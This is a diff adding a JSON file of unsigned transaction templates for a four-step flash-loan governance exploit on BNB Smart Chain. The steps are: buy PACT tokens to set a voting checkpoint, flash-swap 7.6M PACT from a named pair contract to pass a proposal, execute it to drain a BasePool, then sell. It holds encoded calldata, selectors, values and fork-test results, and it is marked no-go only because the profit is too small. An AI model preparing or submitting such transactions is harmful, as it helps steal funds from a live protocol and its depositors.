@@ -1,0 +1,48 @@
+{
+ "chain": "bsc",
+ "chainId": 56,
+ "note": "Unsigned call templates for EX-13 BSC residual cycle. Deploy Attacker.sol first (forge script Exploit.s.sol PHASE=DEPLOY_BUY). No key/nonce/signature included. NO-GO: live net ~$0.20 after gas < $5.",
+ "contract_source": "Attacker.sol",
+ "phases": [
+  {
+   "step": 1,
+   "phase": "DEPLOY_BUY",
+   "target": "<deployed Attacker address>",
+   "function": "constructor + buyPact(uint256)",
+   "selector": "0x91f12a24",
+   "data": "0x91f12a24000000000000000000000000000000000000000000000000006a94d74f430000",
+   "value_wei": "30000000000000000",
+   "note": "Deploy Attacker then call buyPact{value:0.03 BNB}; msg.value must equal wbnbIn; creates prior-block checkpoint for >2.489M PACT threshold (fork: 2,903,601.409 PACT)."
+  },
+  {
+   "step": 2,
+   "phase": "PROPOSE",
+   "target": "<deployed Attacker address>",
+   "function": "prepareAttack(uint256)",
+   "selector": "0x34a748df",
+   "data": "0x34a748df00000000000000000000000000000000000000000006495cd356e2412e000000",
+   "value_wei": "0",
+   "note": "Run in a later block than step 1. Flash-swaps 7.6M PACT from PactSwap pair 0x645C3f33b357b5E67D546a10715C90C562556090, creates default proposal with 4 BasePool actions; fork recorded forVotes 10,503,601.409 PACT >= quorum 9,958,271.4."
+  },
+  {
+   "step": 3,
+   "phase": "EXECUTE",
+   "target": "<deployed Attacker address>",
+   "function": "executeAndDrain()",
+   "selector": "0xaae3a904",
+   "data": "0xaae3a904",
+   "value_wei": "0",
+   "note": "Run after proposal Succeeded: 64,800 BSC blocks (~8.1h at 0.45s/block). Drains BasePool 1 PACT + 0.001 BNB (live fork drained 1e18 PACT wei + 999999999999999 wei)."
+  },
+  {
+   "step": 4,
+   "phase": "SELL",
+   "target": "<deployed Attacker address>",
+   "function": "sellAllPact()",
+   "selector": "0x0dba9e49",
+   "data": "0x0dba9e49",
+   "value_wei": "0",
+   "note": "Sell PACT back to pair, unwrap WBNB to BNB. Fork net after deploy+gas +0.000447257 BNB ~ $0.197 (before ETH<->BSC bridge)."
+  }
+ ]
+}
